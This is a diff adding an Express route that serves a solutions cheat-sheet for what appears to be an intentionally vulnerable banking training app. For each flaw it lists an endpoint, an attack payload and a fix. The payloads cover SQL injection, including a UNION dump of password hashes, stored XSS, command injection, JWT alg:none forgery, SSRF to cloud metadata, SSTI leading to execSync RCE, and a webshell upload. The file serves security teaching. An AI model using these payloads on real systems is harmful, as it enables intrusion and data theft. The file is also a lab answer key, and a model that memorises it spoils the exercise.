@@ -1,0 +1,68 @@
+// Private cheat-sheet data: per-vuln endpoint, payload, what it proves, one-line fix.
+// Served to the hidden /solutions page and exported to SOLUTIONS.md by scripts/gen-solutions.js.
+const express = require('express');
+const { requireAuth } = require('../middleware/auth');
+const router = express.Router();
+
+const SOLUTIONS = [
+  { key: 'sqli', name: 'SQL Injection (login)', endpoint: 'POST /api/auth/login',
+    payload: `{ "email": "' OR '1'='1' -- ", "password": "x" }`,
+    proves: 'Auth bypass — logs in as the first user without a valid password.',
+    fix: 'Use parameterized queries (prepared statements); never concatenate input into SQL.' },
+  { key: 'sqli', name: 'SQL Injection (search, UNION)', endpoint: 'GET /api/transactions/search?q=',
+    payload: `q=%' UNION SELECT 1,email,password_hash,role,5,6 FROM users-- -`,
+    proves: 'Dumps every user email + password hash via UNION.',
+    fix: 'Parameterized query + LIKE CONCAT(?); validate column count server-side.' },
+  { key: 'blind_sqli', name: 'Blind SQL Injection (time-based)', endpoint: 'GET /api/transactions/check?note=',
+    payload: `note=x' OR IF(SUBSTRING((SELECT password_hash FROM users LIMIT 1),1,1)='a',SLEEP(3),0)-- -`,
+    proves: 'Extracts data one character at a time from response timing.',
+    fix: 'Parameterized query; identical responses; add query timeouts.' },
+  { key: 'xss', name: 'Stored XSS (ticket reply)', endpoint: 'POST /api/tickets/:id/reply',
+    payload: `{ "body_html": "<img src=x onerror=alert(document.cookie)>" }`,
+    proves: 'Script runs for anyone (incl. admin) who views the ticket.',
+    fix: 'Encode/sanitize on output (DOMPurify / escape), set a strict CSP, never dangerouslySetInnerHTML.' },
+  { key: 'cmd_injection', name: 'Command Injection (diagnostics)', endpoint: 'POST /api/admin/diagnostics/ping',
+    payload: `{ "host": "127.0.0.1; id" }`,
+    proves: 'Runs arbitrary OS commands as the server user.',
+    fix: 'Validate host is a real IP/hostname; use execFile (no shell) with an arg array.' },
+  { key: 'idor', name: 'IDOR / Broken Access Control', endpoint: 'GET /api/accounts/:id  &  /api/accounts/statements/:id',
+    payload: `GET /api/accounts/2   (an id you don't own)`,
+    proves: 'Read another customer’s balance and statement.',
+    fix: 'Check resource.user_id === req.user on every read; deny by default.' },
+  { key: 'csrf', name: 'CSRF (money transfer)', endpoint: 'POST /api/transactions/transfer',
+    payload: `<form action="http://127.0.0.1:4000/api/transactions/transfer" method="POST">… auto-submit with the victim cookie …</form>`,
+    proves: 'A third-party page moves the victim’s money using their session cookie.',
+    fix: 'Require a CSRF token (double-submit) and set SameSite=Lax/Strict on the auth cookie.' },
+  { key: 'jwt', name: 'JWT Forgery (alg:none / weak secret)', endpoint: 'cookie "token" on any /api route',
+    payload: `header {"alg":"none"} payload {"sub":3,"role":"admin"} with empty signature`,
+    proves: 'Forge an admin token with no signing key.',
+    fix: 'Strong secret + algorithm allow-list (["HS256"]); reject alg:none.' },
+  { key: 'mass_assignment', name: 'Mass Assignment (privilege escalation)', endpoint: 'PATCH /api/profile',
+    payload: `{ "full_name": "x", "role": "admin" }`,
+    proves: 'A normal user promotes themselves to admin.',
+    fix: 'Explicit allow-list of updatable fields; never spread req.body into the update.' },
+  { key: 'ssrf', name: 'SSRF (verify external account)', endpoint: 'POST /api/ssrf/verify-account',
+    payload: `{ "url": "http://127.0.0.1:4000/api/admin/security" }  or  http://169.254.169.254/latest/meta-data/`,
+    proves: 'Server fetches internal-only resources / cloud metadata.',
+    fix: 'Scheme + host allow-list; resolve DNS and block private/loopback/link-local ranges; no redirects.' },
+  { key: 'ssti', name: 'SSTI → RCE (report generator)', endpoint: 'POST /api/admin/report',
+    payload: `{ "template": "{{ range.constructor('return process.mainModule.require(\\\\'child_process\\\\').execSync(\\\\'id\\\\')')() }}" }`,
+    proves: 'Template engine compiles input into code execution.',
+    fix: 'Never compile user input as a template; pass it as data into a fixed template.' },
+  { key: 'file_upload', name: 'Unrestricted Upload → webshell', endpoint: 'POST /api/upload',
+    payload: `multipart file "document" named shell.html / shell.svg containing script, then open /uploads/shell.html`,
+    proves: 'Attacker-controlled file served from the app origin runs in victims’ browsers.',
+    fix: 'Extension + MIME allow-list, random names, store outside the web-served/executable path.' },
+  { key: 'race', name: 'Race Condition (double-spend)', endpoint: 'POST /api/transactions/transfer',
+    payload: `Fire N concurrent transfers of the full balance before the first UPDATE commits.`,
+    proves: 'Balance goes negative — money spent more than once.',
+    fix: 'Single DB transaction with SELECT … FOR UPDATE row lock (or atomic conditional UPDATE).' },
+  { key: 'misconfig', name: 'Security Misconfiguration (CORS + headers)', endpoint: 'any /api route (Origin header)',
+    payload: `Origin: https://evil.example  ->  response reflects it with Access-Control-Allow-Credentials: true`,
+    proves: 'Any site can read authenticated responses; missing security headers.',
+    fix: 'CORS origin allow-list (no reflect-with-credentials); helmet for CSP/HSTS/frameguard/etc.' },
+];
+
+router.get('/', requireAuth, (req, res) => res.json({ solutions: SOLUTIONS }));
+
+module.exports = { router, SOLUTIONS };
